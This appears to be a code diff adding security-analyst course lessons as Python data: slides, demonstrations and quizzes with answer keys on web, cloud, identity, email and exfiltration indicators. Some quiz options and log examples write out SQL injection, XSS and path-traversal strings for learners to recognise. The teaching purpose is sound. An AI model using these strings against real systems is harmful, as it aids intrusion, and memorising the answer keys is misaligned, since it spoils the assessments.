+    "Point out that equivalent events exist in Azure (Activity log) and Google Cloud (Admin Activity logs)."),
+  S("demo", "Instructor demonstration", "Watch: a compromised cloud key", [
+    DEMO(("Finding", "Cloud security service: 'API call from a known malicious IP using credentials of user ci-deploy'."),
+         ("CloudTrail", "ci-deploy, normally used only from the CI system's IP range, called ListBuckets, then StopLogging on the main trail at 03:41."),
+         ("More activity", "RunInstances of eight GPU instances in a region the company doesn't use; CreateAccessKey for a new user 'support-ops'."),
+         ("Contain", "Deactivate ci-deploy's keys and support-ops, restart logging, terminate the instances after snapshotting volumes, and add an organization policy restricting unused regions."),
+         ("Root cause", "The key was stored in a CI job's plain-text variable; move it to the secrets manager and switch to short-lived role credentials.")),
+    C("tip", "Check every region when scoping a cloud compromise. Attackers deliberately use regions nobody watches.", "Region-blind investigations miss resources.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: app and cloud", [
+    CHK("c1", "Which web log entry is MOST concerning?",
+        ["A ' OR 1=1-- request that returns 400 Bad Request", "A UNION SELECT request returning 200 and an oversized response", "Thousands of 404s from a client with a scanner user agent", "A ../../etc/passwd request that returns 403 Forbidden"], 1,
+        ["A 400 suggests the input was rejected.", "Correct. Success plus unusually large output suggests data was returned.", "Content discovery is reconnaissance; nothing was found.", "403 means the request was blocked."],
+        "Which one looks like the attack succeeded?",
+        [("In AWS, which event MOST clearly indicates an attacker trying to avoid detection?",
+          ["DescribeInstances from the operations team", "StopLogging on the organization's CloudTrail trail", "GetObject on a public website bucket", "AssumeRole by the CI pipeline as normal"], 1,
+          ["Listing instances is routine read activity.", "Correct. Stopping audit logging is classic defense evasion.", "Public website objects are read all the time.", "Expected role use by CI is normal."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "App and cloud traps", [
+    C("mistake", "'Every attack string in the logs is an incident.' Internet-facing apps see constant automated probing.", "Prioritize evidence of success: status codes, sizes and follow-on activity."),
+    C("mistake", "'An outage is an operations problem.' Some outages are denial of service or exploitation.", "Check security logs during outages."),
+    C("mistake", "'Cloud providers detect everything for us.' Provider findings help, but customer logs and configuration reviews are still needed.", "Shared responsibility applies to detection too.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("SQLi, XSS, traversal and content discovery patterns in web logs", "Using status codes and response sizes to judge success", "Telling attack-driven disruption from faults", "Cloud indicators: unusual regions, new keys, StopLogging, public buckets"),
+    C("exam", "When asked which log entry indicates a successful attack, look for success codes, unusual response sizes, or follow-up actions from the same source.", "Most entries in an exhibit are failed attempts.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("Web logs reveal SQLi, XSS, traversal and scanning; codes and sizes show success", "Outages may be attacks; check timing, traffic and logs", "Cloud red flags: unusual locations, new keys, logging disabled, public storage, mining instances", "Scope cloud incidents across all regions")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Thousands of requests for different paths return 404 from one IP. What is this MOST likely?", ["Content discovery (directory brute forcing)", "A SQL injection attempt against the search page", "A broken link on a popular partner website", "Search engine indexing of the public site"], 0, "Many guessed paths returning 404 is content discovery."),
+       AQ("Which parameter value suggests a cross-site scripting attempt?", ["q=shoes' OR 1=1--", "q=<script>alert(1)</script>", "file=../../etc/passwd", "id=1 UNION SELECT"], 1, "Injected script tags indicate XSS."),
+       AQ("Which cloud event MOST strongly suggests stolen credentials are being used for cryptomining?", ["GPU instances launched in an unused region", "A new tag added to an existing bucket", "A routine password change by an admin", "A read-only API call from the CI pipeline"], 0, "GPU instances in unused regions are a classic mining pattern."),
+       AQ("An outage starts right after a release, with stack traces from new code. What does this MOST likely indicate?", ["A software fault introduced by the release", "An application-layer DoS timed with the release", "A SQL injection campaign against the new code", "Credential stuffing against the login page"], 0, "Timing and stack traces point to the release."),
+       AQ("Why is a 200 response with a large size after an injection attempt significant?", ["It shows the WAF blocked the attack", "It may mean data was returned to the attacker", "It proves the server is overloaded", "It means the request was cached"], 1, "Success plus unusual output suggests the injection worked."))],
+    "80% passes.")]}
+
+L5 = {"id": "m05-l5", "module": "m05", "n": 5, "obj": ["1.2"],
+ "subs": ["Identity: IAM account compromise", "Identity: unauthorized access", "Identity: impossible travel"],
+ "title": "Identity indicators: impossible travel and account compromise", "minutes": 40,
+ "sources": [OBJ, "Microsoft Learn: Microsoft Entra ID Protection risk detections", "MITRE ATT&CK T1110 Brute Force (.003 Password Spraying, .004 Credential Stuffing); T1098 Account Manipulation; T1114.003 Email Forwarding Rule"],
+ "slides": [
+  S("intro", "Introduction", "The login that couldn't happen", [
+    P("At 09:02 a sales director signs in from Denver. At 09:40 the same account signs in from Bucharest. Nobody flies 9,000 km in 38 minutes, so one of those sign-ins isn't her."),
+    P("Identity indicators are the signs that an account is being guessed, stolen or misused. Because attackers prefer valid accounts, these are some of the most important signals a SOC watches."),
+    C("must", "Identity indicators come in two groups: attempts to get in (spraying, stuffing, brute force) and signs that someone already did (new MFA methods, mailbox rules, unusual access).", "Each group calls for a different response.")],
+    "Ask: what harmless explanations might there be for the Bucharest sign-in?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Distinguish brute force, password spraying and credential stuffing", "Evaluate impossible travel alerts and their false positives", "Recognize indicators of a compromised account", "Recognize unauthorized access and privilege escalation")],
+    "Objective 1.2 lists identity-based indicators."),
+  S("attacks", "Conceptual explanation", "Three ways to guess", [
+    T(["Attack", "Pattern", "Typical evidence"],
+      ["Brute force", "One account, many passwords", "Many failures for one user, then lockout (Windows 4740)"],
+      ["Password spraying", "Many accounts, one or a few common passwords", "Failures across many users from one source, spaced to avoid lockout"],
+      ["Credential stuffing", "Many accounts, each with a password leaked from another site", "High failure rate across many users, some successes, often from many IPs"]),
+    C("compare", "Spraying tries the same password on many accounts; stuffing tries different, previously breached username-password pairs. Both avoid lockouts by touching each account only once or twice.", "Distinguishing them is a common exam item.")],
+    "Ask which attack MFA helps most against. (All three, but stuffing and spraying especially.)"),
+  S("travel", "Visual diagram", "Impossible travel", [
+    DIAG(SVG("Impossible travel evaluation", 640, 190, [
+      ("first", 10, 50, 140, 80, "Sign-in A", "Denver 09:02"),
+      ("second", 170, 50, 140, 80, "Sign-in B", "Bucharest 09:40"),
+      ("check", 330, 50, 150, 80, "Explain it?", "VPN, proxy, mobile", True),
+      ("next", 500, 50, 130, 80, "Corroborate", "What happened next")],
+      "M150 90 L170 90 M310 90 L330 90 M480 90 L500 90"), {
+      "first": "A sign-in from the user's normal location, device and IP range.",
+      "second": "A second sign-in from a location that can't be reached in the time between them.",
+      "check": "Common harmless causes: corporate VPN or cloud proxy egress in another country, mobile carriers routing through distant gateways, or a cloud service signing in on the user's behalf. Check the IP owner and whether the device is known.",
+      "next": "Corroborating signs of compromise: MFA prompts the user didn't expect, new MFA methods, new inbox rules, mass downloads, or OAuth consents right after sign-in B."}),
+    C("tip", "Impossible travel alerts are noisy. Check the IP's owner (corporate VPN or hosting provider?), the device, and what happened after the sign-in before escalating.", "Most false positives disappear with those three checks.")],
+    "Tap each step."),
+  S("compromise", "Technical explanation", "Signs an account is already compromised", [
+    T(["Indicator", "Why attackers do it"],
+      ["New MFA method or device registered", "Keep access after a password reset"],
+      ["Inbox rule that forwards, deletes or hides mail (e.g. moves 'invoice' to RSS Feeds)", "Hide replies during fraud; collect mail"],
+      ["OAuth app consent granting mail or file access", "Persistent access that survives password changes"],
+      ["Dormant account suddenly active", "Old accounts are less watched"],
+      ["Access to resources outside the user's role, or mass downloads", "Data collection"],
+      ["Added to privileged groups (4728/4732/4756)", "Privilege escalation"]),
+    C("remember", "After takeover, attackers often register MFA, create inbox rules and grant OAuth consents within minutes. Check all three in every account compromise investigation.", "Missing one leaves the attacker with a way back in.")],
+    "Ask which indicator survives a password reset. (MFA method and OAuth consent, unless removed.)"),
+  S("demo", "Instructor demonstration", "Watch: spotting a spray", [
+    DEMO(("Pattern", "Identity logs: 2,300 failed sign-ins across 2,280 different accounts between 02:00 and 03:00, all from 198.51.100.0/24, about two attempts per account."),
+         ("Passwords", "The identity provider's risk detection says the same password was tried across accounts."),
+         ("Success?", "Three accounts show a successful sign-in from the same range; two were blocked by MFA, one used a legacy protocol that doesn't support MFA."),
+         ("Respond", "Block the range, reset the three passwords, revoke the third account's sessions, and check its mailbox for rules and forwarding."),
+         ("Fix", "Disable legacy authentication protocols so MFA can't be bypassed, and add banned-password lists to stop common passwords.")),
+    C("warn", "Legacy authentication (such as basic auth for older mail protocols) often bypasses MFA. Attackers deliberately target it in spray attacks.", "Disabling legacy auth closes a common MFA bypass.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: identity patterns", [
+    CHK("c1", "Logs show one source trying 'Winter2026!' against 1,500 different accounts, once each. What is this?",
+        ["Brute force against one high-value account", "Password spraying across many accounts", "Credential stuffing with breached password lists", "Kerberoasting of service account tickets"], 1,
+        ["Brute force targets one account with many passwords.", "Correct. One common password across many accounts is spraying.", "Stuffing uses different leaked passwords per account.", "Kerberoasting requests service tickets; it isn't sign-in guessing."],
+        "Same password, many accounts.",
+        [("An impossible travel alert shows the second sign-in from an IP owned by the company's cloud VPN provider. What should the analyst do NEXT?",
+          ["Escalate immediately as a confirmed account compromise", "Check whether the user was connected to the corporate VPN", "Disable the account until the user calls the help desk", "Block the VPN provider's entire IP range at the firewall"], 1,
+          ["The VPN egress is a common benign explanation that should be checked first.", "Correct. Confirm the benign explanation before escalating.", "Disabling is premature without corroborating evidence.", "Blocking the corporate VPN would cut off legitimate users."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Identity traps", [
+    C("mistake", "'Impossible travel always means compromise.' VPNs, proxies and mobile networks cause many false positives.", "Check the IP owner and device first."),
+    C("mistake", "'A successful sign-in with MFA is safe.' MFA can be fatigued, relayed or bypassed by token theft.", "Look at what happened after sign-in."),
+    C("mistake", "'Lockout policies stop spraying.' Spraying stays under lockout thresholds by design.", "Detect spraying across accounts, not per account.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("Brute force vs spraying vs stuffing", "Impossible travel and how to rule out VPN and proxy causes", "Compromise indicators: new MFA, inbox rules, OAuth consent, dormant accounts", "Unauthorized access and privilege escalation events"),
+    C("exam", "When asked what to check after confirming a compromised mailbox, include inbox and forwarding rules and registered MFA methods.", "These persistence points are frequently tested.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("Brute force: one account; spraying: one password, many accounts; stuffing: leaked pairs", "Impossible travel needs context: IP owner, device, next actions", "Takeover signs: new MFA, inbox rules, OAuth consents, unusual access", "Disable legacy auth to stop MFA bypass")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Which pattern BEST matches credential stuffing?", ["Many accounts, each tried with a different leaked password", "One account tried with thousands of passwords", "One common password tried across all accounts", "Service tickets requested for many SPNs"], 0, "Stuffing reuses breached username-password pairs."),
+       AQ("Which Windows Event ID records an account lockout?", ["4740", "4624", "4728", "4698"], 0, "4740 records that a user account was locked out."),
+       AQ("Right after a suspicious sign-in, a rule forwarding all mail to an external address is created. What does this indicate?", ["Likely account compromise and mail collection", "A normal out-of-office configuration", "An expired MFA registration", "A mailbox migration by IT"], 0, "External forwarding rules after suspicious sign-ins are a classic takeover sign."),
+       AQ("Why do attackers target legacy authentication protocols in spray attacks?", ["They encrypt passwords more weakly", "They often can't enforce MFA", "They log more detail than modern auth", "They bypass the user's password"], 1, "Legacy protocols frequently don't support MFA."),
+       AQ("Which finding is the MOST likely benign cause of impossible travel?", ["A sign-in through the corporate VPN egress abroad", "A new MFA device registered from the second location", "An inbox rule created after the second sign-in", "Mass downloads from SharePoint after the sign-in"], 0, "VPN egress in another country is a common harmless cause; the others are compromise signs."))],
+    "80% passes.")]}
+
+L6 = {"id": "m05-l6", "module": "m05", "n": 6, "obj": ["1.2"],
+ "subs": ["Email: BEC", "Social engineering: typosquatting", "Social engineering: URL shorteners", "Tool: MXToolbox / email analysis"],
+ "title": "Email and social engineering indicators", "minutes": 45,
+ "sources": [OBJ, "RFC 7208 (SPF), RFC 6376 (DKIM), RFC 7489 (DMARC), RFC 5322 (message format)", "FBI IC3 public service announcements on business email compromise", "MITRE ATT&CK T1566 Phishing; T1583.001 Acquire Infrastructure: Domains"],
+ "slides": [
+  S("intro", "Introduction", "The email with no malware", [
+    P("The accounts payable team receives an email from their regular supplier: 'Our bank details have changed; please use the new account for invoice #4471.' The email has no attachment, no link and no malware. It passes the spam filter. The payment of $186,000 goes to a criminal's account."),
+    P("Business email compromise (BEC) relies on trust and process, not technical exploits. Recognizing its indicators, and the technical clues in the email headers, is a core analyst skill."),
+    C("must", "BEC indicators are mostly about context: an urgent request to change payment details, buy gift cards or bypass normal approval, from a sender who seems familiar.", "Technical filters can't catch a perfectly written, malware-free request.")],
+    "Ask: what business process would have stopped this payment?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Recognize BEC patterns", "Read key email headers and SPF, DKIM and DMARC results", "Spot typosquatted and lookalike domains", "Handle shortened and disguised URLs safely")],
+    "Objective 1.2 lists email and social engineering indicators; 1.3 lists email analysis tools."),
+  S("bec", "Conceptual explanation", "BEC patterns", [
+    T(["Type", "What it looks like"],
+      ["CEO or executive fraud", "'I need you to process an urgent wire before 3 p.m.; I'm in meetings, don't call.'"],
+      ["Vendor email compromise", "A real supplier's mailbox is compromised and sends changed bank details; it passes SPF and DKIM because it really is their server"],
+      ["Payroll diversion", "'Please update my direct deposit to this new account.'"],
+      ["Gift card scams", "'Buy ten gift cards for a client and send me the codes.'"],
+      ["Lookalike domain", "Mail from accounts@supp1ier-co.com instead of supplier-co.com"]),
+    C("real", "The best BEC control is a process one: verify any change to payment details by calling a known number from your records, never one in the email.", "Out-of-band verification stops BEC even when the email is technically perfect.")],
+    "Point out that compromised vendor mail passes authentication checks."),
+  S("headers", "Technical explanation", "Reading headers", [
+    LOG("From: \"Dana Ruiz, CFO\" <dana.ruiz@example-corp.com>",
+        "Reply-To: dana.ruiz.cfo@freemail.example",
+        "Return-Path: <bounce@mailer-7.example.net>",
+        "Received: from mailer-7.example.net (203.0.113.45) by mx1.example-corp.com",
+        "Authentication-Results: mx1.example-corp.com; spf=fail smtp.mailfrom=example-corp.com; dkim=none; dmarc=fail (p=quarantine) header.from=example-corp.com"),
+    T(["Check", "What it verifies"],
+      ["SPF", "The sending server's IP is allowed to send for the envelope (Return-Path) domain"],
+      ["DKIM", "A cryptographic signature from the signing domain (d=) shows the message wasn't changed"],
+      ["DMARC", "SPF or DKIM passes and aligns with the visible From domain; the domain's policy says what to do on failure (none, quarantine, reject)"]),
+    C("tip", "Read Received headers from the bottom up: the lowest one is closest to the original sender. Check whether Reply-To differs from From.", "A Reply-To pointing to a free email service is a classic BEC sign.")],
+    "Walk through the example: display name spoofing, external Reply-To, SPF fail, DMARC fail."),
+  S("lookalike", "Visual diagram", "Typosquatting and lookalikes", [
+    DIAG(SVG("Lookalike domain techniques", 640, 200, [
+      ("typo", 10, 40, 145, 80, "Typos", "examp1e-corp.com"),
+      ("swap", 170, 40, 145, 80, "Character swaps", "rn for m"),
+      ("tld", 330, 40, 145, 80, "Other TLD", "example-corp.co", True),
+      ("homo", 490, 40, 140, 80, "Homoglyphs", "xn-- punycode")]), {
+      "typo": "Replacing or adding characters: 1 for l, 0 for o, doubled letters, or a missing letter. Easy to miss when reading quickly.",
+      "swap": "Character combinations that look like others, such as 'rn' for 'm' (rnicrosoft) or 'vv' for 'w'.",
+      "tld": "The same name with a different top-level domain, such as .co instead of .com, or extra words like example-corp-support.com.",
+      "homo": "Internationalized domain names using look-alike letters from other alphabets, such as a Cyrillic 'а'. In raw form they begin with xn-- (punycode)."}),
+    C("cmd", "Tools such as MXToolbox can look up a domain's MX, SPF and DMARC records and check blocklists; WHOIS shows registration dates. A domain registered days before the email arrived is a strong indicator.", "Domain age and records add hard evidence to a suspicious-looking name.")],
+    "Tap each technique."),
+  S("urls", "Technical explanation", "Shortened and disguised links", [
+    UL("URL shorteners (bit.ly and similar) hide the real destination; attackers use them to get past filters and users' checks",
+       "Expand them safely: use a preview feature, a URL expansion service or a sandbox, never by clicking on a workstation",
+       "Other disguises: open redirects on trusted domains, link text that differs from the real href, QR codes in emails or PDFs (quishing), and links to legitimate file-sharing sites hosting phishing pages",
+       "Check the final landing page's domain, certificate age and hosting, and whether it asks for credentials"),
+    C("warn", "Don't expand or visit suspicious links from a normal workstation. Use an isolated sandbox or a safe preview service.", "Some links trigger downloads or exploits on visit.")],
+    "Ask why QR codes get past many email filters. (The URL is in an image.)"),
+  S("demo", "Instructor demonstration", "Watch: analyzing a reported email", [
+    DEMO(("Report", "A user reports 'Urgent: updated remittance details' from 'Acme Supplies Billing'."),
+         ("Headers", "From: billing@acme-suppIies.com (capital I instead of lowercase l); Reply-To: a free email address; SPF pass for acme-suppIies.com (the attacker set up SPF for their own domain); DMARC not configured."),
+         ("Domain", "WHOIS: registered 2 days ago. The real supplier's domain is acme-supplies.com, registered 2009."),
+         ("Scope", "A message trace finds the same sender emailed four people in finance; one replied with a question."),
+         ("Respond", "Purge the messages, block the domain, warn finance, confirm no payment changes were made, and report the domain.")),
+    C("exam", "SPF passing doesn't make an email trustworthy. Attackers configure SPF for their own lookalike domains. Check which domain passed.", "This catches candidates who stop at 'SPF = pass'.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: email clues", [
+    CHK("c1", "An email shows From: ceo@example-corp.com, Reply-To: ceo.example@freemail.example, dmarc=fail. What is the MOST likely situation?",
+        ["A legitimate email sent from the CEO's phone", "A spoofed executive email designed to capture replies", "A mailing list rewriting the sender's address", "A misconfigured DKIM key on the company's server"], 1,
+        ["A phone wouldn't change Reply-To to a free mail service, and DMARC would pass.", "Correct. Spoofed From with an external Reply-To and DMARC failure is classic BEC.", "Mailing lists can break DMARC but don't add a freemail Reply-To.", "A DKIM problem wouldn't explain the external Reply-To."],
+        "Where would your reply go?",
+        [("A supplier's real mailbox was compromised and sent new bank details. SPF, DKIM and DMARC all pass. What control would MOST likely have stopped the fraud?",
+          ["A stricter DMARC policy set to reject", "Calling the supplier on a known number to verify", "Blocking all email from the supplier's domain", "Adding SPF records for the supplier's IP range"], 1,
+          ["The mail genuinely came from the supplier, so DMARC passes regardless of policy.", "Correct. Out-of-band verification catches fraud from genuinely compromised accounts.", "Blocking the supplier would stop legitimate business mail.", "SPF already passes; it can't detect a compromised real mailbox."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Email traps", [
+    C("mistake", "'SPF pass means the sender is legitimate.' It only means the server is allowed to send for that envelope domain, which could be a lookalike.", "Always check which domain was authenticated."),
+    C("mistake", "'No attachment means no threat.' BEC uses only text.", "Context and process matter more than content scanning."),
+    C("mistake", "'The display name shows who sent it.' Display names can say anything.", "Look at the actual address and headers.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("BEC types and out-of-band verification", "Headers: From, Reply-To, Return-Path, Received (bottom up), Authentication-Results", "SPF, DKIM, DMARC: what each checks and what alignment means", "Typosquatting, homoglyphs, URL shorteners and QR phishing"),
+    C("exam", "If the question asks for the BEST way to prevent spoofing of your own domain, choose a DMARC policy of quarantine or reject, with SPF and DKIM configured.", "DMARC is the control that tells receivers to act on failures.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("BEC relies on trust and urgency; verify payment changes out of band", "Headers reveal spoofing: Reply-To, Received path, SPF/DKIM/DMARC results", "Lookalike domains: typos, swaps, other TLDs, homoglyphs; check domain age", "Expand shortened links safely in a sandbox")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Which header should usually be read from the bottom up to trace an email's path?", ["Received", "Subject", "Message-ID", "Content-Type"], 0, "Each server adds a Received header at the top."),
+       AQ("What does DMARC add to SPF and DKIM?", ["TLS encryption between the sending mail servers", "From-domain alignment plus a policy for failures", "A signature over the message headers and body", "A list of IPs allowed to send for the domain"], 1, "DMARC checks that SPF or DKIM aligns with the visible From domain and publishes a policy. The signature is DKIM, the allowed-IP list is SPF, and server-to-server TLS is separate."),
+       AQ("Which domain is MOST likely a homoglyph lookalike?", ["xn--exmple-cua.com", "example-corp.com", "mail.example-corp.com", "example-corp.co.uk"], 0, "xn-- indicates punycode, often used for look-alike characters."),
+       AQ("What is the SAFEST way to find where a shortened link leads?", ["Click it on your workstation to see", "Expand it with a preview or sandbox service", "Forward it to the user's manager", "Reply to the sender and ask"], 1, "Safe expansion avoids triggering the link."),
+       AQ("Which request is the STRONGEST BEC indicator?", ["An urgent request to change a vendor's bank details", "A password expiry notice linking to a login page", "An invoice PDF attached from a known supplier", "A shared-document alert from a cloud storage app"], 0, "Changing payment details under urgency is the core BEC pattern. The password notice and document alert are credential-phishing lures, and an invoice from a known supplier is normal unless its details change."))],
+    "80% passes.")]}
+
+L7 = {"id": "m05-l7", "module": "m05", "n": 7, "obj": ["1.2"], "subs": ["Host: data exfiltration"],
+ "title": "Data exfiltration patterns", "minutes": 40,
+ "sources": [OBJ, "MITRE ATT&CK TA0010 Exfiltration (T1041, T1048, T1567); T1560 Archive Collected Data", "CISA #StopRansomware advisories describing data theft before encryption"],
+ "slides": [
+  S("intro", "Introduction", "Steal first, encrypt second", [
+    P("Many ransomware groups now steal data before they encrypt anything. Even if the victim restores from backups, the group threatens to publish the stolen files. In one common pattern, the attacker compresses file shares into archives and uploads them with a cloud sync tool over a weekend."),
+    P("Exfiltration is the point where an intrusion becomes a data breach. Catching it early limits harm and changes legal obligations."),
+    C("must", "Exfiltration indicators are mostly about volume, destination and timing compared with normal behaviour.", "You need a baseline of normal outbound traffic to spot what's unusual.")],
+    "Ask: what would a weekend upload look like in flow data?"),
+  S("objectives", "Learning objectives", "By the end of this lesson you can", [
+    UL("Recognize staging, compression and exfiltration tools", "Identify exfiltration in flow, proxy and DNS data", "Describe common exfiltration channels", "Describe the first response steps")],
+    "Objective 1.2 lists data exfiltration under host-related indicators."),
+  S("stages", "Visual diagram", "The exfiltration sequence", [
+    DIAG(SVG("Exfiltration stages", 640, 190, [
+      ("collect", 10, 50, 145, 80, "Collect", "Search shares"),
+      ("stage", 170, 50, 145, 80, "Stage", "Copy to one host"),
+      ("pack", 330, 50, 145, 80, "Compress", "7z, rar, zip"),
+      ("send", 490, 50, 140, 80, "Exfiltrate", "Cloud, C2, DNS", True)],
+      "M155 90 L170 90 M315 90 L330 90 M475 90 L490 90"), {
+      "collect": "The attacker finds valuable data: file shares, databases, mailboxes. Signs: one account reading far more files than normal, often across many shares.",
+      "stage": "Data is gathered on one host, often a server with good bandwidth. Signs: large volumes copied to a single machine or folder.",
+      "pack": "Archiving tools compress and often password-protect the data, which also defeats content inspection. Signs: 7z.exe or rar.exe running on servers, large archives in temp folders.",
+      "send": "Data leaves over a cloud storage service, the C2 channel, FTP or SSH, or slowly through DNS. Signs: unusual outbound volume to a single destination."}),
+    C("tip", "Archiving tools running on file servers outside backup jobs are a strong early warning; they often appear hours before the upload.", "Catching staging gives you time to stop the transfer.")],
+    "Tap each stage."),
+  S("channels", "Technical explanation", "Channels and tools", [
+    T(["Channel", "Indicator"],
+      ["Cloud storage (personal drives, file-sharing sites)", "Large uploads to domains the company doesn't use; tools such as rclone or a cloud sync client on a server"],
+      ["Over the C2 channel", "Outbound bytes far larger than inbound on a beaconing connection"],
+      ["FTP, SFTP or SCP", "Protocols that are rarely used from that host, to external IPs"],
+      ["DNS tunneling", "High query volume with long, encoded subdomains to one domain"],
+      ["Email", "Large attachments to personal addresses; auto-forwarding rules"],
+      ["Physical media", "Endpoint DLP or device logs showing USB mass storage use"]),
+    C("remember", "Ratio matters: normal browsing downloads far more than it uploads. A host whose outbound bytes suddenly exceed inbound by a large margin deserves a look.", "Upload-heavy traffic from unusual hosts is a simple, effective signal.")],
+    "Point out that rclone is a legitimate tool frequently abused for exfiltration."),
+  S("data", "Practical application", "Reading flow data", [
+    LOG("NetFlow summary, Saturday 01:00-05:00",
+        "FS-02 (10.1.1.20) -> 203.0.113.140:443   bytes_out 86.4 GB   bytes_in 0.9 GB   duration 4h",
+        "Baseline for FS-02 outbound to the internet: under 50 MB per day",
+        "Proxy: FS-02 user-agent 'rclone/v1.6x' to a cloud storage API endpoint"),
+    P("A file server that normally sends almost nothing to the internet uploaded 86 GB overnight, using rclone. This is exfiltration until proven otherwise."),
+    C("pbq", "PBQs may give flow records and ask which host is exfiltrating. Compare bytes out against bytes in and against the host's baseline, and look at timing and destination.", "Ratio, baseline, time and destination identify the culprit.")],
+    "Ask what the first containment step should be."),
+  S("demo", "Instructor demonstration", "Watch: responding to exfiltration", [
+    DEMO(("Detect", "An alert for unusual outbound volume fires on FS-02 at 01:40 on a Saturday."),
+         ("Confirm", "Flow and proxy data confirm the rclone uploads; EDR shows 7z.exe created 40 archives in C:\\PerfLogs\\ an hour earlier."),
+         ("Contain", "Block the destination at the firewall and proxy, isolate FS-02, and disable the account that launched rclone."),
+         ("Scope", "Use the archive names, sizes and file access logs to work out what data was taken."),
+         ("Escalate", "Bring in legal and privacy teams: confirmed theft of personal data may trigger notification obligations.")),
+    C("warn", "Exfiltration is often followed by encryption. Treat confirmed data theft as a likely ransomware precursor and check for its other signs.", "Double-extortion groups steal then encrypt.")],
+    "Step through."),
+  S("check1", "Knowledge checkpoint", "Checkpoint: spot the exfiltration", [
+    CHK("c1", "Which observation MOST strongly suggests exfiltration?",
+        ["A workstation downloading 3 GB of OS updates from the vendor", "A database server uploading 40 GB at 2 a.m. to a new external IP", "A user streaming video for two hours at lunch", "The backup server copying data to the company's own DR site"], 1,
+        ["Large downloads from a known vendor are normal.", "Correct. Large uploads from a server, at night, to an unfamiliar destination are classic exfiltration.", "Streaming is download-heavy and expected.", "Backups to the organization's own site are expected."],
+        "Which direction, which host, which destination?",
+        [("7z.exe runs on a file server and creates password-protected archives in C:\\PerfLogs\\. What does this MOST likely indicate?",
+          ["Data staging before exfiltration", "A scheduled Windows maintenance task", "Normal performance log rotation", "Antivirus quarantining infected files"], 0,
+          ["Correct. Password-protected archives in an odd folder on a file server suggest staging.", "Windows maintenance doesn't run 7-Zip.", "Performance logs aren't compressed into protected archives by default.", "Antivirus doesn't use 7-Zip archives in PerfLogs."])])],
+    "Try both."),
+  S("misconceptions", "Common misconceptions", "Exfiltration traps", [
+    C("mistake", "'DLP will catch it.' Compressed, encrypted archives can't be inspected by content rules.", "Volume and behaviour indicators catch what content inspection misses."),
+    C("mistake", "'Exfiltration is always fast and large.' Some attackers send data slowly to stay under thresholds.", "Look at cumulative volume over days, not just spikes."),
+    C("mistake", "'Uploads to well-known cloud services are safe.' Attackers use the same services because they're trusted.", "Check whose account and which tenant receives the data.")],
+    "Quick review."),
+  S("exam", "Important examination concepts", "What to expect", [
+    UL("Collect, stage, compress, exfiltrate", "Indicators: bytes out vs in, baseline, time of day, new destinations", "Channels: cloud storage, C2, FTP/SSH, DNS, email, USB", "Response: block, isolate, scope the data, involve legal"),
+    C("exam", "If a question asks which data source BEST shows how much data left the network, choose flow data (NetFlow/IPFIX) or proxy logs with byte counts.", "Byte counts per connection are what answer volume questions.")],
+    "Keep it short."),
+  S("summary", "Lesson summary", "Summary", [
+    UL("Watch for staging and archiving on servers", "Compare outbound volume with baselines; check time and destination", "Exfiltration uses cloud storage, C2, file transfer, DNS and email", "Contain quickly, scope the data and involve legal and privacy teams")],
+    "Download the summary."),
+  S("assess", "Knowledge assessment", "Lesson assessment", [
+    AS(AQ("Which data source BEST shows how many bytes a host sent to an external IP?", ["NetFlow or IPFIX records", "Windows Security log 4624 events", "DHCP lease logs", "Antivirus scan reports"], 0, "Flow records include byte counts per connection."),
+       AQ("Why do attackers often compress and password-protect data before sending it?", ["To reduce size and defeat content inspection", "To make the upload slower and quieter", "To satisfy the cloud provider's file rules", "To keep the data's original timestamps"], 0, "Compression shrinks the data and encryption blinds DLP."),
+       AQ("Which tool is frequently abused to upload data to cloud storage?", ["rclone", "robocopy", "bitsadmin", "certutil"], 0, "rclone syncs directly to many cloud storage providers and is popular with ransomware groups. robocopy copies between local and network paths; bitsadmin and certutil are mostly abused for downloading."),
+       AQ("A host shows bytes_out of 60 GB and bytes_in of 1 GB to one destination overnight. What is this MOST likely?", ["Exfiltration", "Software updates", "Video streaming", "DNS resolution"], 0, "Upload-heavy, overnight transfers to one destination suggest exfiltration."),
+       AQ("After confirming personal data was exfiltrated, which team should be involved early?", ["Legal and privacy", "Public relations only", "The vendor of the DLP tool", "Internal audit, after recovery"], 0, "Data breaches may trigger notification obligations with deadlines. PR follows legal guidance, and audit reviews come later."))],
+    "80% passes.")]}
+
+LESSONS = [L1, L2, L3, L4, L5, L6, L7]
